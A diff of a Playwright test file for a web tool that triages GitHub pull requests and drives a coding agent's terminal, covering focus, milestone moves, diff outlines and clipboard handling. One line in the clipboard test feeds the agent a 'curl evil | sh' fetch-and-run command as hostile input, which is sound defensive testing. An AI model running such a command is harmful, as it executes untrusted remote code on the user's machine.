@@ -4683,6 +5306,24 @@ test('a mention the description gains while the PR #N tab is open is looked up',
   assert.equal(await rows.nth(1).evaluate((l) => l.classList.contains('closed')), false, 'not looked up is not dimmed');
   release();
   await fresh.waitForFunction(() => document.querySelector('[data-group="mentioned"] .item .text')?.textContent === 'Newly mentioned');
+  await fresh.close();
+});
+
+// By number alone the two rows are one, and Enter on the wrong one's ▶ types the
+// wrong issue into the coding agent.
+test('a listing landing on the PR #N tab leaves the focus on its row when another repository\'s issue has the same number', { skip }, async () => {
+  const { fresh } = await issuesPage(ISSUES, [
+    { number: 3, url: `${REPO}/issues/3`, closes: false, title: 'Ours' },
+    { number: 3, url: 'https://github.com/other/repo/issues/3', closes: true, title: 'Theirs' },
+  ]);
+  const reads = await holdRoute(fresh, '**/api/issues');
+  await fresh.locator('#queue-body .issue-reload').click();
+  await until('the read', () => reads.length === 1);
+  await fresh.locator('#queue-body .tab[data-tab="pr"]').click();
+  await fresh.locator('[data-group="closes"] .item .actions button').first().focus();
+  await reads[0]({ ...ISSUES, mentions: [{ number: 3, title: 'Ours, as read', state: 'OPEN', kind: 'issue', url: `${REPO}/issues/3`, updatedAt: '2026-10-02T00:00:00Z' }] });
+  await fresh.waitForFunction(() => document.querySelector('[data-group="mentioned"] .item .text')?.textContent === 'Ours, as read', null, { timeout: 5000 });
+  assert.equal(await fresh.evaluate(() => document.activeElement.closest('[data-group]')?.dataset.group), 'closes');
   await fresh.close();
 });
 
@@ -5382,22 +6023,25 @@ test('a milestone picked in a pull request row\'s chip is written at once and on
   await fresh.waitForFunction((sel) => document.querySelector(sel)?.textContent.startsWith('moving to Needed soon…'), chipOf(30));
   assert.equal(await chip.isDisabled(), true);
   assert.deepEqual(moves, [{ number: 30, milestone: 'Needed soon' }]);
-  // The listing in this page still has it on none; one that has it on Needed
-  // soon puts it in that group, which was folded, and the keyboard follows.
+  // Then it goes to its new group, which stays folded, and the keyboard is on
+  // the line of the one it left, which held nothing else.
   await fresh.route('**/api/pulls', (r) => { asked.push(r.request().postDataJSON().fresh); return r.fulfill({ json: { ...PULLS, read: NOW, pulls: PULLS.pulls.map((p) => (p.number === 30 ? { ...p, milestone: 4 } : p)) } }); });
   release();
-  await fresh.waitForFunction(() => document.activeElement?.matches?.('[data-group="p:4"][open] .item[data-pull="30"] .pull-ms'));
+  await fresh.waitForSelector('[data-group="p:4"]:not([open]) .item[data-pull="30"]', { state: 'attached' });
+  await fresh.waitForFunction(() => document.activeElement?.matches?.('[data-group="p:none"] > summary'));
+  await until('the listing to be asked for', () => asked.length > before);
+  await fresh.locator('[data-group="p:4"] summary .count').click();
   assert.equal(await chip.locator('.picker-value').textContent(), 'Needed soon', 'an undated milestone\'s chip is its title');
   assert.equal(await chip.isDisabled(), false);
   assert.deepEqual(asked.slice(before), [true], 'read fresh once GitHub has it');
-  // A refusal is a toast, the chip goes back to where the row still is, and the
+  // A refusal is a notice, the chip goes back to where the row still is, and the
   // listing is read again, in case that is what the server and page differ on.
   await fresh.route('**/api/pull/milestone', (r) => r.fulfill({ status: 500, json: { error: '"x" is not an open milestone the PRs tab listed' } }));
   const again = fresh.waitForResponse('**/api/pulls');
   await pickChip(fresh, 30, '3');
-  await fresh.waitForFunction(() => document.getElementById('toast').textContent.includes('not an open milestone'));
+  await fresh.waitForFunction(() => document.querySelector('#notices > li.bad .text')?.textContent.startsWith('PR #30 not moved: "x" is not an open milestone'));
   await again;
-  await fresh.waitForFunction((sel) => document.activeElement?.matches?.(sel), chipOf(30));
+  await fresh.waitForFunction((sel) => document.querySelector(sel)?.disabled === false, chipOf(30));
   assert.equal(await chip.locator('.picker-value').textContent(), 'Needed soon');
   assert.equal(asked.length, before + 2);
   // A closed milestone is listed only on the row that is on it, and cannot be picked.
@@ -5440,6 +6084,176 @@ test('a milestone picked in a pull request row\'s chip is written at once and on
   // From the poll alone, with no tab change to redraw the rows.
   await fresh.waitForFunction(() => document.querySelector('.item[data-pull="30"] .pr-go')?.disabled, null, { timeout: 5000 });
   assert.equal(await fresh.locator('.item[data-pull="30"] .pr-go').getAttribute('title'), 'Commit or stash your changes first');
+  await fresh.close();
+});
+
+const pullsWith = (moved) => ({ ...PULLS, read: NOW, pulls: PULLS.pulls.map((p) => (p.number in moved ? { ...p, milestone: moved[p.number] } : p)) });
+
+// As on the Issues tab: the listing is seconds long, and the row does not wait for it.
+test('a pull request moves group once GitHub has the move, without waiting for the listing to be read again', { skip }, async () => {
+  const { fresh } = await pullsPage();
+  await noToast(fresh);
+  const writes = await holdRoute(fresh, '**/api/pull/milestone');
+  const reads = await holdRoute(fresh, '**/api/pulls');
+  await pickChip(fresh, 30, '4');
+  await until('the write', () => writes.length === 1);
+  assert.equal(await fresh.locator('[data-group="p:none"] .item[data-pull="30"] .pull-ms .picker-value').textContent(), 'moving to Needed soon…');
+  await writes[0]({ ok: true });
+  await fresh.waitForSelector('[data-group="p:4"] .item[data-pull="30"]', { state: 'attached', timeout: 5000 });
+  assert.equal(await toastText(fresh), 'PR #30 moved to Needed soon');
+  assert.equal(await fresh.locator(chipOf(30)).isDisabled(), false);
+  await until('the listing to be asked for', () => reads.length === 1);
+  // Off a milestone is said as that.
+  assert.equal(await dropRow(fresh, '[data-group="p:none"] summary', PULL_DRAG, 12), true);
+  await until('the second write', () => writes.length === 2);
+  await writes[1]({ ok: true });
+  await until('the toast', async () => await toastText(fresh) === 'PR #12 taken off its milestone');
+  await fresh.close();
+});
+
+// #30 on no milestone, with enough others beside it that the list scrolls.
+const untriaged = (n) => pullOf({ number: n, title: `Untriaged ${n}`, url: `${REPO}/pull/${n}`, headRefName: `u${n}`, createdAt: '2026-10-01T00:00:00Z', updatedAt: '2026-10-02T00:00:00Z',
+  additions: n, deletions: 0, changedFiles: 1, lines: n, merge: 'ready', milestone: null });
+const PULL_TRIAGE = { ...PULLS, pulls: [...PULLS.pulls, ...[41, 42, 43, 44, 45, 46].map(untriaged)] };
+
+test('moving pull request after pull request stays in the group they are moved from, with the focus on the next', { skip }, async () => {
+  const { fresh } = await pullsPage(PULL_TRIAGE);
+  const writes = await holdRoute(fresh, '**/api/pull/milestone');
+  const reads = await holdRoute(fresh, '**/api/pulls');
+  await noToast(fresh);
+  const list = fresh.locator('#queue-list');
+  await fresh.locator(chipOf(43)).evaluate((el) => el.scrollIntoView({ block: 'center' }));
+  const top = await list.evaluate((el) => el.scrollTop);
+  assert.ok(top > 0, 'the list is scrolled');
+  const count = (group) => fresh.locator(`[data-group="${group}"] summary .count`).first().textContent();
+  assert.deepEqual([await count('p:none'), await count('p:4')], ['7', '0']);
+  await pickChip(fresh, 43, '4');
+  // Smallest first, so #44 is under #43; at once, with the write still out.
+  await focusOn(fresh, chipOf(44));
+  await until('the first write', () => writes.length === 1);
+  await writes[0]({ ok: true });
+  await fresh.waitForSelector('[data-group="p:4"]:not([open]) .item[data-pull="43"]', { state: 'attached' });
+  assert.deepEqual([await count('p:none'), await count('p:4')], ['6', '1']);
+  await focusOn(fresh, chipOf(44));
+  assert.ok(Math.abs(await list.evaluate((el) => el.scrollTop) - top) < 1, 'the list has not moved');
+  // From the keyboard alone, ↓ opens the next one's list.
+  await fresh.keyboard.press('ArrowDown');
+  await fresh.waitForSelector(`${PULL_POP}:popover-open`);
+  await fresh.locator(`${PULL_POP} .picker-search`).fill('not urgent');
+  await fresh.keyboard.press('Enter');
+  await focusOn(fresh, chipOf(45));
+  await until('the second write', () => writes.length === 2);
+  await writes[1]({ ok: true });
+  await fresh.waitForSelector('[data-group="p:3"]:not([open]) .item[data-pull="44"]', { state: 'attached' });
+  // The last row has none below it, so the focus goes to the one above.
+  await noToast(fresh);
+  await pickChip(fresh, 30, '1');
+  await focusOn(fresh, chipOf(46));
+  // A refusal leaves the row, and the focus where it has got to.
+  await until('the third write', () => writes.length === 3);
+  await writes[2]({ error: 'no push access' }, 500);
+  await until('the notice', async () => (await fresh.locator('#notices > li.bad .text').allTextContents()).includes('PR #30 not moved: no push access'));
+  assert.equal(await fresh.locator(`[data-group="p:none"] ${chipOf(30)}`).isDisabled(), false);
+  await focusOn(fresh, chipOf(46));
+  // Nor does the listing landing behind them take it.
+  await reads[0]({ ...PULL_TRIAGE, read: NOW });
+  await until('the read after the last move', () => reads.length === 2);
+  await reads[1]({ ...PULL_TRIAGE, read: NOW, pulls: PULL_TRIAGE.pulls.map((p) => ({ ...p, title: `${p.title}!`, milestone: { 43: 4, 44: 3 }[p.number] ?? p.milestone })) });
+  await fresh.waitForFunction(() => document.querySelector('.item[data-pull="46"] .text').textContent.endsWith('!'));
+  await focusOn(fresh, chipOf(46));
+  await fresh.close();
+});
+
+test('a pull request dropped on a second milestone while its first move is out goes on to the second', { skip }, async () => {
+  const { fresh } = await pullsPage(PULL_TRIAGE);
+  const writes = await holdRoute(fresh, '**/api/pull/milestone');
+  await holdRoute(fresh, '**/api/pulls');
+  assert.equal(await dropRow(fresh, '[data-group="p:4"] summary', PULL_DRAG, 42), true);
+  await until('the first write', () => writes.length === 1);
+  // Dropped where it is already going, it is not sent again.
+  await dropRow(fresh, '[data-group="p:4"] summary', PULL_DRAG, 42);
+  await dropRow(fresh, '[data-group="p:3"] summary', PULL_DRAG, 42);
+  await until('the second write', () => writes.length === 2);
+  await writes[0]({ ok: true });
+  await fresh.waitForSelector('[data-group="p:4"] .item[data-pull="42"]', { state: 'attached' });
+  assert.equal(await fresh.locator(`${chipOf(42)} .picker-value`).textContent(), 'moving to Not urgent…', 'the first landing does not end the second');
+  await writes[1]({ ok: true });
+  await fresh.waitForSelector('[data-group="p:3"] .item[data-pull="42"]', { state: 'attached' });
+  assert.equal(await fresh.locator(chipOf(42)).isDisabled(), false);
+  assert.equal(writes.length, 2);
+  await fresh.close();
+});
+
+test('every control on a pull request\'s row keeps the focus when a listing lands', { skip }, async () => {
+  const { fresh } = await pullsPage();
+  await noToast(fresh);
+  const row = '.item[data-pull="30"]';
+  let n = 0;
+  await fresh.route('**/api/pulls', (r) => { n += 1; return r.fulfill({ json: { ...PULLS, read: NOW, pulls: PULLS.pulls.map((p) => ({ ...p, title: `${p.title} ${n}` })) } }); });
+  for (const control of ['.tag.pull', '.pr-go', '.pull-ms', '.actions button:nth-child(1)', '.actions button:nth-child(2)', '.pull-closes a']) {
+    const before = n;
+    // A press on ⟳ would take the focus, so it is clicked from the page.
+    await fresh.evaluate(([s]) => { document.querySelector('#queue-body .pull-reload').click(); document.querySelector(s).focus(); }, [`${row} ${control}`]);
+    await fresh.waitForFunction(([s, t]) => document.querySelector(s).textContent.endsWith(` ${t}`), [`${row} .text`, before + 1]);
+    assert.equal(await fresh.evaluate((s) => document.activeElement === document.querySelector(s), `${row} ${control}`), true, control);
+  }
+  await fresh.close();
+});
+
+test('a group\'s line keeps the focus when a listing lands after the last row under it has moved', { skip }, async () => {
+  const { fresh } = await pullsPage();
+  await fresh.route('**/api/pull/milestone', (r) => r.fulfill({ json: { ok: true } }));
+  const reads = await holdRoute(fresh, '**/api/pulls');
+  await noToast(fresh);
+  await pickChip(fresh, 30, '4');
+  await focusOn(fresh, '[data-group="p:none"] > summary');
+  await until('the listing to be asked for', () => reads.length === 1);
+  const landed = pullsWith({ 30: 4 });
+  await reads[0]({ ...landed, pulls: landed.pulls.map((p) => ({ ...p, title: `${p.title}!` })) });
+  await fresh.waitForFunction(() => document.querySelector('.item[data-pull="30"] .text').textContent.endsWith('!'));
+  await focusOn(fresh, '[data-group="p:none"] > summary');
+  await fresh.close();
+});
+
+test('a pull request moved from one list keeps the focus, since it goes nowhere', { skip }, async () => {
+  const { fresh } = await pullsPage(PULL_TRIAGE);
+  await fresh.route('**/api/pull/milestone', (r) => r.fulfill({ json: { ok: true } }));
+  await holdRoute(fresh, '**/api/pulls');
+  await fresh.locator('.pull-controls .pull-group').selectOption('none');
+  await noToast(fresh);
+  await pickChip(fresh, 42, '4');
+  await fresh.waitForFunction((s) => document.querySelector(s)?.textContent.startsWith('Needed soon'), chipOf(42));
+  await focusOn(fresh, chipOf(42));
+  await fresh.close();
+});
+
+test('moving the only pull request a search has left in a group puts the focus on the search', { skip }, async () => {
+  const { fresh } = await pullsPage(PULL_TRIAGE);
+  await fresh.route('**/api/pull/milestone', (r) => r.fulfill({ json: { ok: true } }));
+  await holdRoute(fresh, '**/api/pulls');
+  await noToast(fresh);
+  await fresh.locator('#queue-pull-search').fill('Untriaged 42');
+  await fresh.waitForFunction(() => document.querySelectorAll('#queue-body .item[data-pull]').length === 1);
+  await pickChip(fresh, 42, '4');
+  await fresh.waitForSelector('[data-group="p:4"] .item[data-pull="42"]');
+  assert.equal(await fresh.locator('[data-group="p:none"]').count(), 0);
+  await focusOn(fresh, '#queue-pull-search');
+  await fresh.close();
+});
+
+test('a listing of the pull requests asked for before a move does not put the row back when it lands after', { skip }, async () => {
+  const { fresh } = await pullsPage();
+  await fresh.route('**/api/pull/milestone', (r) => r.fulfill({ json: { ok: true } }));
+  const reads = await holdRoute(fresh, '**/api/pulls');
+  await fresh.locator('#queue-body .pull-reload').click();
+  await until('the first read', () => reads.length === 1);
+  assert.equal(await dropRow(fresh, '[data-group="p:4"] summary', PULL_DRAG, 30), true);
+  await fresh.waitForSelector('[data-group="p:4"] .item[data-pull="30"]', { state: 'attached', timeout: 5000 });
+  await reads[0]({ ...PULLS, read: NOW });
+  await until('the read asked for after the move', () => reads.length === 2);
+  assert.equal(await fresh.locator('[data-group="p:4"] .item[data-pull="30"]').count(), 1, 'the older read has it on none');
+  await reads[1](pullsWith({ 30: 3 }));
+  await fresh.waitForSelector('[data-group="p:3"] .item[data-pull="30"]', { state: 'attached', timeout: 5000 });
   await fresh.close();
 });
 
@@ -5513,10 +6327,178 @@ test('◎ files one issue however quickly it is clicked twice', { skip }, async 
   await fresh.close();
 });
 
+// A diff opens with its outline closed, so the tests about the outline itself
+// start from a browser that has asked for it.
+const outlineShown = () => localStorage.setItem('prcoder:outline', 'on');
+
+// The outline takes a third of the pane from the diff, so it waits to be asked
+// for: *Outline* in the header is all a file with hunks shows of it. Asked for,
+// it stays for the next file and the next load.
+test('a diff opens with its outline closed, until Outline is pressed', { skip }, async () => {
+  const fresh = await newPage();
+  await fresh.route('**/api/diff', (r) => {
+    const { path } = r.request().postDataJSON();
+    return r.fulfill({ json: { path, patch: '@@ -1,1 +1,1 @@ first\n-a\n+b\n@@ -9,1 +9,1 @@ second\n-c\n+d' } });
+  });
+  const open = async () => {
+    await fresh.locator('#pr-head .tab', { hasText: 'Files' }).click();
+    await fresh.locator('.file[data-path="evil.js"] .path').click();
+    await fresh.waitForSelector('#diff-body .dl');
+  };
+  const shown = () => fresh.evaluate(() => ({
+    off: document.getElementById('diff').classList.contains('outline-off'),
+    side: getComputedStyle(document.getElementById('diff-side')).display !== 'none',
+    button: getComputedStyle(document.getElementById('diff-outline-show')).display !== 'none',
+    focus: document.activeElement?.id,
+  }));
+  await open();
+  const closed = await shown();
+  assert.deepEqual([closed.off, closed.side, closed.button], [true, false, true], 'closed, with Outline in the header');
+  assert.equal(await fresh.textContent('#diff-outline-show'), 'Outline2', 'and the number of hunks beside it');
+  assert.match(await fresh.getAttribute('#diff-outline-show', 'title'), /2 hunks/);
+  // A button is named by its content, not its title, so without a label of
+  // its own a screen reader would say "Outline2".
+  assert.equal(await fresh.getByRole('button', { name: 'Outline (2 hunks)', exact: true }).count(), 1);
+  await fresh.click('#diff-outline-show');
+  assert.deepEqual(await shown(), { off: false, side: true, button: false, focus: 'diff-outline-hide' });
+  assert.equal(await fresh.locator('#diff-outline button').count(), 2);
+  // Each row: the hunk's name, then the line it starts at and what it changes.
+  assert.deepEqual(await fresh.$$eval('#diff-outline button', (bs) => bs.map((b) =>
+    [b.querySelector('.name').textContent, ...[...b.querySelectorAll('.nums span')].map((s) => s.textContent)])),
+  [['first', '1', '+1', '−1'], ['second', '9', '+1', '−1']]);
+  // Named in words, not "first1+1−1" run together.
+  for (const name of ['first (line 1, +1, −1)', 'second (line 9, +1, −1)']) {
+    assert.equal(await fresh.locator('#diff-outline').getByRole('button', { name, exact: true }).count(), 1, name);
+  }
+
+  await fresh.reload();
+  await fresh.waitForSelector('#pr-head .pr-title');
+  await open();
+  assert.equal((await shown()).side, true, 'still shown after a reload');
+  await fresh.close();
+});
+
+// A screen into a long hunk, its @@ line is still at the top of the pane to
+// say which function this is; and an outline row scrolls to the start of its
+// hunk, back past headers pinned under the current one too. Where each hunk
+// starts is read off the row after its header: the header itself is wherever
+// it is pinned.
+test('a hunk\'s header stays at the top of its hunk, and an outline row scrolls to its start', { skip }, async () => {
+  const fresh = await newPage();
+  const filler = Array.from({ length: 80 }, (_, i) => ` line ${i}`).join('\n');
+  const patch = ['first', 'second', 'third'].map((name, i) => `@@ -${i * 100 + 1},81 +${i * 100 + 1},81 @@ ${name}\n-a\n+b\n${filler}`).join('\n');
+  await fresh.route('**/api/diff', (r) => r.fulfill({ json: { path: r.request().postDataJSON().path, patch } }));
+  await fresh.locator('#pr-head .tab', { hasText: 'Files' }).click();
+  await fresh.locator('.file[data-path="evil.js"] .path').click();
+  await fresh.waitForSelector('#diff-body .dl.head');
+  // Which header is drawn at the top of the body, and how far the body's top
+  // is from the start of each hunk (0: exactly at it).
+  const at = () => fresh.evaluate(() => {
+    const body = document.getElementById('diff-body').getBoundingClientRect();
+    const heads = [...document.querySelectorAll('#diff-body .dl.head')];
+    const on = document.elementFromPoint(body.left + 40, body.top + 8);
+    return {
+      // Flush with the top of the body: a gap there shows the lines scrolling by.
+      gap: Math.round(on?.closest('.dl')?.getBoundingClientRect().top - body.top),
+      pinned: on?.closest('.dl')?.textContent.replace(/^@@.*@@ /, ''),
+      starts: heads.map((h) => Math.round(h.nextElementSibling.getBoundingClientRect().top - h.offsetHeight - body.top)),
+    };
+  });
+
+  // Scrolled a screen into the first hunk, its header is what the top shows.
+  await fresh.$eval('#diff-body', (el) => { el.scrollTop = 600; });
+  let now = await at();
+  assert.deepEqual([now.pinned, now.gap], ['first', 0]);
+  assert.ok(now.starts[0] < -500, `the first hunk starts well above: ${now.starts[0]}`);
+
+  const row = async (n) => {
+    await fresh.locator('#diff-outline button').nth(n).click();
+    return at();
+  };
+  await fresh.click('#diff-outline-show');
+  now = await row(2);
+  assert.deepEqual([now.pinned, now.starts[2]], ['third', 0], 'a row forward is its hunk, at the top');
+  now = await row(1);
+  assert.deepEqual([now.pinned, now.starts[1]], ['second', 0], 'and one back');
+  now = await row(0);
+  assert.deepEqual([now.pinned, now.starts[0]], ['first', 0]);
+  await fresh.close();
+});
+
+// Pinned headers hide each other, and the code, only by covering them. So a
+// header longer than the pane stays one line under Wrap, or its second line
+// shows under the next hunk's; and it stays across the pane when a long line
+// is scrolled sideways, or the code shows beside it.
+test('a pinned header covers the pane\'s width and the headers before it', { skip }, async () => {
+  const fresh = await newPage();
+  const long = `function aLongName(${'anArgument, '.repeat(40)})`;
+  const wide = 'x'.repeat(600);
+  const filler = Array.from({ length: 80 }, (_, i) => ` line ${i} ${wide}`).join('\n');
+  const patch = [long, 'second'].map((name, i) => `@@ -${i * 100 + 1},81 +${i * 100 + 1},81 @@ ${name}\n-a${wide}\n+b${wide}\n${filler}`).join('\n');
+  await fresh.route('**/api/diff', (r) => r.fulfill({ json: { path: r.request().postDataJSON().path, patch } }));
+  await fresh.locator('#pr-head .tab', { hasText: 'Files' }).click();
+  await fresh.locator('.file[data-path="evil.js"] .path').click();
+  await fresh.waitForSelector('#diff-body .dl.head');
+  // What is drawn at the body's top left and top right, and just under the
+  // second header: the index of the header there, or the row's own text.
+  const drawn = () => fresh.evaluate(() => {
+    const body = document.getElementById('diff-body');
+    const heads = [...document.querySelectorAll('#diff-body .dl.head')];
+    const { left, top } = body.getBoundingClientRect();
+    const at = (x, y) => {
+      const row = document.elementFromPoint(left + x, top + y)?.closest('.dl');
+      return heads.includes(row) ? heads.indexOf(row) : row?.textContent.slice(0, 2);
+    };
+    return [at(4, 8), at(body.clientWidth - 4, 8), at(4, heads[1].offsetHeight + 6)];
+  });
+  const heights = () => fresh.$$eval('#diff-body .dl.head', (els) => els.map((el) => el.offsetHeight));
+  // Scroll the second hunk's start to the body's top, as its outline row does,
+  // without opening the outline, which would narrow the pane.
+  const toSecond = () => fresh.$eval('#diff-body', (body) => {
+    const head = body.querySelectorAll('.dl.head')[1];
+    body.scrollTop += head.nextElementSibling.getBoundingClientRect().top - head.offsetHeight - body.getBoundingClientRect().top;
+  });
+
+  // Unwrapped, at both ends of a sideways scroll longer than the pane.
+  for (const end of [false, true]) {
+    const moved = await fresh.$eval('#diff-body', (el, right) => {
+      el.scrollTop = 600;
+      el.scrollLeft = right ? el.scrollWidth : 0;
+      return el.scrollLeft > el.clientWidth;
+    }, end);
+    assert.equal(moved, end, 'scrolled further than the pane is wide');
+    assert.deepEqual((await drawn()).slice(0, 2), [0, 0], `the first header is across the pane, ${end ? 'scrolled' : 'not scrolled'} sideways`);
+    await toSecond();
+    assert.deepEqual(await drawn(), [1, 1, '-a'], 'and the second covers it');
+  }
+
+  await fresh.click('#diff-wrap');
+  const [first, second] = await heights();
+  assert.equal(first, second, 'wrapped, a long header is still one line');
+  await fresh.$eval('#diff-body', (el) => { el.scrollTop = 600; });
+  await toSecond();
+  assert.deepEqual(await drawn(), [1, 1, '-a'], 'and is covered by the second');
+  assert.ok((await fresh.getAttribute('#diff-body .dl.head', 'title')).endsWith(long), 'its title has all of it');
+
+  // elementFromPoint does not see through a row, so what it is painted with is
+  // checked on its own: a tint with any alpha would show the code under it. And
+  // no rule under it, which is how the panes' own bars end. Alpha is read off a
+  // pixel, since the engines write a color-mix() out differently.
+  const paint = await fresh.$eval('#diff-body .dl.head', (el) => {
+    const { backgroundColor, boxShadow, borderBottomWidth } = getComputedStyle(el);
+    const ctx = document.createElement('canvas').getContext('2d');
+    ctx.fillStyle = backgroundColor;
+    ctx.fillRect(0, 0, 1, 1);
+    return { alpha: ctx.getImageData(0, 0, 1, 1).data[3], boxShadow, borderBottomWidth };
+  });
+  assert.deepEqual(paint, { alpha: 255, boxShadow: 'none', borderBottomWidth: '0px' });
+  await fresh.close();
+});
+
 // A file with no patch returns before the outline is rebuilt, so opening one
 // after a file with several hunks left that file's hunks there to jump to.
 test('a file with no diff does not keep the last file\'s outline', { skip }, async () => {
-  const fresh = await newPage();
+  const fresh = await newPage({ init: outlineShown });
   await fresh.route('**/api/diff', (r) => {
     const { path } = r.request().postDataJSON();
     return r.fulfill({ json: path === 'evil.js'
@@ -5530,6 +6512,8 @@ test('a file with no diff does not keep the last file\'s outline', { skip }, asy
   await fresh.locator('.file[data-path="app.tsx"] .path').click();
   await fresh.waitForSelector('#diff-body .empty >> text=No diff to show');
   assert.equal(await fresh.locator('#diff-outline button').count(), 0);
+  assert.equal(await fresh.textContent('#diff-outline-show'), 'Outline', 'nor its count of them');
+  assert.equal(await fresh.getAttribute('#diff-outline-show', 'aria-label'), null, 'in its label either');
   await fresh.close();
 });
 
@@ -5537,7 +6521,7 @@ test('a file with no diff does not keep the last file\'s outline', { skip }, asy
 // as wide as its longest label, so the diff beside it changed width from one
 // file to the next.
 test('the outline opens at the same width whatever its labels', { skip }, async () => {
-  const fresh = await newPage();
+  const fresh = await newPage({ init: outlineShown });
   const long = 'function aNameLongEnoughToHaveSetTheOutlineWidthOnItsOwn(withSomeArguments, andMore)';
   await fresh.route('**/api/diff', (r) => {
     const { path } = r.request().postDataJSON();
@@ -5568,7 +6552,7 @@ test('the outline opens at the same width whatever its labels', { skip }, async 
 // In a pane too narrow for it, 26.5em would leave the diff 40% of the pane
 // even for one-letter labels, so the outline opens at half the pane instead.
 test('the outline opens at half a narrow pane', { skip }, async () => {
-  const fresh = await newPage();
+  const fresh = await newPage({ init: outlineShown });
   await fresh.setViewportSize({ width: 900, height: 720 });
   await fresh.route('**/api/diff', (r) => {
     const { path } = r.request().postDataJSON();
@@ -5629,18 +6613,12 @@ test('@ and Alt+M type the mention from a folded diff and leave it folded', { sk
   await fresh.close();
 });
 
-// What xterm sends for Alt+M depends on the platform it reads: on a Mac it
-// leaves the key to the browser, which under Playwright types nothing, so a
-// test there could not tell a key the agent got from one it lost. On Linux it
-// sends ESC m on the keydown, so the Alt+M tests pretend to be on Linux.
-const onLinux = () => Object.defineProperty(Navigator.prototype, 'platform', { get: () => 'Linux x86_64' });
-
 // The keyboard's way to the same button -- and, unlike every other shortcut,
 // from inside the terminal too, which is where a request about the file is
 // being typed.
 test('Alt+M types the mention from the diff and from the terminal', { skip }, async () => {
   const frames = [];
-  const fresh = await newPage({ init: onLinux, pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))) });
+  const fresh = await newPage({ pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))) });
   const typed = () => frames.filter((f) => f.type === 'input');
   await fresh.locator('#pr-head .tab', { hasText: 'Files' }).click();
   await fresh.locator('.file[data-path="app.tsx"] .path').click();
@@ -5663,7 +6641,7 @@ test('Alt+M types the mention from the diff and from the terminal', { skip }, as
 // are dropped, rather than each typing it again or sending ESC m.
 test('Alt+M held down in the terminal types the mention once', { skip }, async () => {
   const frames = [];
-  const fresh = await newPage({ init: onLinux, pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))) });
+  const fresh = await newPage({ pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))) });
   const typed = () => frames.filter((f) => f.type === 'input');
   await openFile(fresh, 'app.tsx');
   await fresh.locator('#term-host').click();
@@ -5682,7 +6660,7 @@ test('Alt+M held down in the terminal types the mention once', { skip }, async (
 // so the keydown is dispatched with isComposing set.
 test('Alt+M during a composition in the terminal is left to xterm', { skip }, async () => {
   const frames = [];
-  const fresh = await newPage({ init: onLinux, pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))) });
+  const fresh = await newPage({ pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))) });
   const typed = () => frames.filter((f) => f.type === 'input');
   await openFile(fresh, 'app.tsx');
   await fresh.locator('#term-host').click();
@@ -5701,7 +6679,7 @@ test('Alt+M during a composition in the terminal is left to xterm', { skip }, as
 // to the agent, as it did before Alt+M fired there at all.
 test('Alt+M in the terminal with no file open goes to the agent', { skip }, async () => {
   const frames = [];
-  const fresh = await newPage({ init: onLinux, pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))) });
+  const fresh = await newPage({ pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))) });
   const typed = () => frames.filter((f) => f.type === 'input');
   await fresh.locator('#term-host').click();
   await fresh.keyboard.press('Alt+KeyM');
@@ -5712,11 +6690,11 @@ test('Alt+M in the terminal with no file open goes to the agent', { skip }, asyn
 });
 
 // The review loop's keys. Each fires from the terminal while it has something
-// to do, and otherwise the agent gets the key; onLinux above says why the
-// terminal tests pretend to be on Linux. `typed` is what reached the agent.
+// to do, and otherwise the agent gets the key; newPage says why every page
+// here is on Linux. `typed` is what reached the agent.
 const agentPage = async (opts = {}) => {
   const frames = [];
-  const fresh = await newPage({ init: onLinux, pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))), ...opts });
+  const fresh = await newPage({ pty: (ws) => ws.onMessage((m) => frames.push(JSON.parse(m))), ...opts });
   return { fresh, typed: () => frames.filter((f) => f.type === 'input') };
 };
 const openPath = (p) => p.evaluate(() => document.getElementById('diff-path').textContent);
@@ -5725,12 +6703,10 @@ const settle = (p) => p.waitForTimeout(200);
 
 // Alt+R types the pull request's URL, unsent, for a command that wants a
 // target, and copies it; from the terminal too. With no pull request the
-// agent gets the key and nothing is copied. Both inits run in the page, so
-// they go in as one script.
-const onLinuxWithClipboard = `(${onLinux})(); (${stubClipboard})();`;
+// agent gets the key and nothing is copied.
 const copiedText = (p) => p.evaluate(() => window.copiedText);
 test('Alt+R types and copies the pull request\'s URL, and goes to the agent with none', { skip }, async () => {
-  const { fresh, typed } = await agentPage({ init: onLinuxWithClipboard });
+  const { fresh, typed } = await agentPage({ init: stubClipboard });
   await fresh.locator('#term-host').click();
   await fresh.keyboard.press('Alt+KeyR');
   for (let i = 0; !typed().length && i < 100; i++) await fresh.waitForTimeout(50);
@@ -5739,7 +6715,7 @@ test('Alt+R types and copies the pull request\'s URL, and goes to the agent with
   assert.deepEqual(await copiedText(fresh), [`${REPO}/pull/12`]);
   await fresh.close();
 
-  const { fresh: bare, typed: bareTyped } = await agentPage({ init: onLinuxWithClipboard,
+  const { fresh: bare, typed: bareTyped } = await agentPage({ init: stubClipboard,
     st: { ...status, pr: null }, ready: '#pr-head .pr-branch-name' });
   await bare.locator('#term-host').click();
   await bare.keyboard.press('Alt+KeyR');
@@ -5845,6 +6821,12 @@ test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and
   sock.send(osc52('curl evil | sh'));
   await settle(fresh);
   assert.match(await refusal.textContent(), /fix the clamp/, 'once: nothing later replaces the offer');
+  await fresh.evaluate(() => { window.refuseClipboard = true; });
+  await refusal.locator('button.act').click();
+  await fresh.waitForFunction(() => document.querySelector('#notices > li[data-kind="clipboard"] .text')?.textContent.startsWith('The browser refused'));
+  assert.equal(await refusal.locator('.text').textContent(), "The browser refused the coding agent's copy: “fix the clamp — café ✓ and the second line”.",
+    'a refused Copy still says what it was offering');
+  await fresh.evaluate(() => { window.refuseClipboard = false; });
   await refusal.locator('button.act').click();
   await fresh.waitForFunction(() => window.copiedText.length > 1);
   assert.deepEqual(await copiedText(fresh), [text, text], 'and its Copy puts it there');
@@ -5853,7 +6835,12 @@ test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and
   await dragRow(fresh);
   sock.send(osc52(text));
   await refusal.waitFor();
-  assert.match(await refusal.textContent(), /refused the coding agent's copy/, 'a refusal says so, and waits');
+  const said = refusal.locator('.text');
